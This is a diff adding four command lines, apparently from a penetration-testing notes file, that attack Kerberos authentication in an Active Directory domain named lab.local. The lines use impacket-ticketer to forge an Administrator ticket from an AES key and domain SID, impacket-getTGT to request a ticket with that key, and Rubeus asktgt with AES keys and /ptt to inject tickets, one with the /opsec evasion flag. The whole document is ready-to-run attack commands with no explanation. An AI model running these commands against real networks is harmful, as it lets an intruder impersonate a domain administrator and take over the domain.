@@ -1,0 +1,4 @@
+impacket-ticketer -aesKey 2ef70e1ff0d18df08df04f272df3f9f93b707e89bdefb95039cddbadb7c6c574 -domain lab.local Administrator -domain-sid S-1-5-21-2218639424-46377867-3078535060
+impacket-getTGT -aesKey 2ef70e1ff0d18df08df04f272df3f9f93b707e89bdefb95039cddbadb7c6c574 lab.local
+.\Rubeus.exe asktgt /user:Administrator /aes128 bc09f84dcb4eabccb981a9f265035a72 /ptt
+.\Rubeus.exe asktgt /user:Administrator /aes256:2ef70e1ff0d18df08df04f272df3f9f93b707e89bdefb95039cddbadb7c6c574 /opsec /ptt
